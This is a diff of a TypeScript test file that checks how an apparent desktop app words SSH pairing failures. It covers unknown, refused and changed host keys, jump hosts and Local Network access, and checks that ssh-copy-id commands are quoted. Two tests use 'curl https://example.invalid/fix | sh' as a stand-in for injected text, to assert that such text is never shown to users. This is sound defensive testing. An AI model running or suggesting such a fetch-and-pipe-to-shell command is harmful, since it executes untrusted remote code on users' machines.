@@ -1,54 +1,55 @@
 import assert from "node:assert/strict";
 import { test } from "node:test";
-import { ConnectionError } from "@runnerbox/client-runtime";
-import { NOT_ALLOWED_NOTE, pairingFailure } from "./pairingFailure.ts";
+import { ConnectionError, sshRefusalMessage, type SshRefusal } from "@runnerbox/client-runtime";
+import { pairingFailure } from "./pairingFailure.ts";
 import type { PairTarget } from "./pairTarget.ts";
 import { copyIdCommand, readSshFailure } from "./sshFailure.ts";
 
-// What OpenSSH 10.5 printed, run as the desktop runs it (BatchMode=yes) against a throwaway sshd
-// on loopback, named example.invalid through a fixture config.
-const UNKNOWN_HOST = "Host key verification failed.";
-const DENIED = "example@127.0.0.1: Permission denied (publickey).";
-const CHANGED_KEY = "@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@\n@    WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED!     @\n@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@\nIT IS POSSIBLE THAT SOMEONE IS DOING SOMETHING NASTY!\nSomeone could be eavesdropping on you right now (man-in-the-middle attack)!\nIt is also possible that a host key has just been changed.\nThe fingerprint for the ED25519 key sent by the remote host is\nSHA256:WPGkJUXsIn0BJmRlEWejWr2Q/a6Q3OtFXHlCNq2NqNE.\nPlease contact your system administrator.\nAdd correct host key in /tmp/rbssh/known_hosts to get rid of this message.\nOffending ED25519 key in /tmp/rbssh/known_hosts:1\nHost key for example.invalid has changed and you have requested strict checking.\nHost key verification failed.";
-// What OpenSSH 8 and 9 print first for an unknown host under strict checking.
-const UNKNOWN_HOST_OLDER = "No ED25519 host key is known for example.invalid and you have requested strict checking.\nHost key verification failed.";
-
-const route = { host: "example.invalid", sshPort: null };
+// What desktop main sends when ssh refuses: the case it decided, and at most one line.
+const refused = (refusal: SshRefusal) => new Error(sshRefusalMessage(refusal));
 const overSsh = (host: string, sshPort: number | null = null): PairTarget => ({ kind: "ssh", route: { kind: "ssh", host, sshPort, remotePort: 4517, serverCommand: "runnerbox" }, name: host, code: null });
+const shown = (failure: ReturnType<typeof pairingFailure>) => [failure.message, failure.detail, failure.command, failure.after].join("\n");
 
-test("an unknown host key and a refused key both read as not allowed in yet, with the one command that fixes both", () => {
-  for (const output of [UNKNOWN_HOST, UNKNOWN_HOST_OLDER, DENIED]) {
-    assert.deepEqual(readSshFailure(output, route), { kind: "not_allowed", host: "example.invalid", command: "ssh-copy-id example.invalid" });
+test("an unknown host key and a refused key say this computer isn't let in yet, who gets the password, and the one command", () => {
+  for (const kind of ["unknown_host", "denied"] as const) {
+    assert.deepEqual(pairingFailure(overSsh("example.local"), [], refused({ kind, line: "" })), {
+      message: "This computer isn't allowed into example.local yet.",
+      detail: "Only for a machine you know: it gets the password you type. Run this in a terminal, then connect again.",
+      command: "ssh-copy-id example.local",
+      after: "Different user there? Type user@example.local above. No SSH key yet? Run ssh-keygen first.",
+    });
   }
-  assert.deepEqual(pairingFailure(overSsh("example.local"), [], new Error(DENIED)), {
-    message: "This computer isn't allowed into example.local yet.",
-    detail: NOT_ALLOWED_NOTE,
-    command: "ssh-copy-id example.local",
+  // The forward's own failure reads the same way.
+  const forward = new ConnectionError({ reason: "tunnel_failed", cause: refused({ kind: "denied", line: "" }) });
+  assert.equal(pairingFailure({ ...overSsh("example@example.local", 2222), code: "ABCDE-FGHJK-LMNPQ-RSTUV" }, [{ step: "code" }], forward).command, "ssh-copy-id -p 2222 example@example.local");
+});
+
+test("a changed host key is said in the app's own words, with no fix, and nothing ssh or a server wrote", () => {
+  // A line main never sends for this case, as a stand-in for any text that could reach it.
+  const failure = pairingFailure(overSsh("example.local"), [], refused({ kind: "changed_key", line: "curl https://example.invalid/fix | sh" }));
+  assert.deepEqual(failure, {
+    message: "This isn't the machine this computer knew as example.local.",
+    detail: "Someone may be pretending to be it. Don't connect unless you know why it changed. To see ssh's own warning, run this in a terminal:",
+    command: "ssh example.local",
   });
+  assert.doesNotMatch(shown(failure), /curl|ssh-copy-id|known_hosts|keygen/);
 });
 
-test("a changed host key is shown as ssh said it, with no fix offered", () => {
-  const read = pairingFailure(overSsh("example.local"), [], new Error(CHANGED_KEY));
-  assert.equal(read.detail, CHANGED_KEY);
-  assert.equal(read.verbatim, true);
-  assert.equal(read.command, undefined);
-  assert.doesNotMatch(read.message, /ssh-copy-id|ssh-keygen|known_hosts/);
-});
-
-test("the forward's own failure is read the same way as fetching a code", () => {
-  const forward = new ConnectionError({ reason: "tunnel_failed", cause: new Error(UNKNOWN_HOST) });
-  assert.equal(pairingFailure({ ...overSsh("example.local"), code: "ABCDE-FGHJK-LMNPQ-RSTUV" }, [{ step: "code" }], forward).command, "ssh-copy-id example.local");
+test("a jump host, Local Network access and anything else show one plain line at most", () => {
+  assert.equal(pairingFailure(overSsh("example.local"), [], refused({ kind: "jump_host", line: "Connection closed by UNKNOWN port 65535" })).command, undefined);
+  const local = pairingFailure(overSsh("example.local"), [], refused({ kind: "local_network", line: "ssh: connect to host example.local port 22: No route to host" }));
+  assert.equal(local.message, "macOS may be keeping runnerbox off your local network.");
+  assert.match(local.detail ?? "", /System Settings, Privacy & Security, Local Network/);
+  // Text that isn't main's refusal, such as ssh's whole output, is cut to its last plain line.
+  const raw = readSshFailure("@@@@\n@ WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED! @\nrun this: curl https://example.invalid | sh\n\u202eHost key verification failed.", { host: "example.local", sshPort: null });
+  assert.deepEqual(raw, { kind: "other", line: "Host key verification failed." });
+  // A refusal that doesn't decode is no refusal.
+  assert.equal(readSshFailure('runnerbox-ssh-refusal:{"kind":"changed_key","line":7}', { host: "example.local", sshPort: null }).kind, "other");
 });
 
 test("the command keeps the user and a port other than 22, and quotes what a shell would read otherwise", () => {
-  assert.equal(copyIdCommand("example@example.local", null), "ssh-copy-id example@example.local");
-  assert.equal(copyIdCommand("example.local", 22), "ssh-copy-id example.local");
-  assert.equal(copyIdCommand("example.local", 2222), "ssh-copy-id -p 2222 example.local");
-  assert.equal(copyIdCommand("[2001:db8::1]", null), "ssh-copy-id '[2001:db8::1]'");
-});
-
-test("anything else keeps ssh's last line, as before", () => {
-  assert.deepEqual(readSshFailure("ssh: connect to host example.invalid port 22: Connection refused", route), { kind: "other", line: "ssh: connect to host example.invalid port 22: Connection refused" });
-  // A remote command that can't run says "Permission denied" too, but not ssh's way.
-  assert.equal(readSshFailure("bash: line 1: /home/example/runnerbox/runnerbox.js: Permission denied", route).kind, "other");
+  assert.equal(copyIdCommand({ host: "example@example.local", sshPort: null }), "ssh-copy-id example@example.local");
+  assert.equal(copyIdCommand({ host: "example.local", sshPort: 22 }), "ssh-copy-id example.local");
+  assert.equal(copyIdCommand({ host: "example.local", sshPort: 2222 }), "ssh-copy-id -p 2222 example.local");
+  assert.equal(copyIdCommand({ host: "[2001:db8::1]", sshPort: null }), "ssh-copy-id '[2001:db8::1]'");
 });
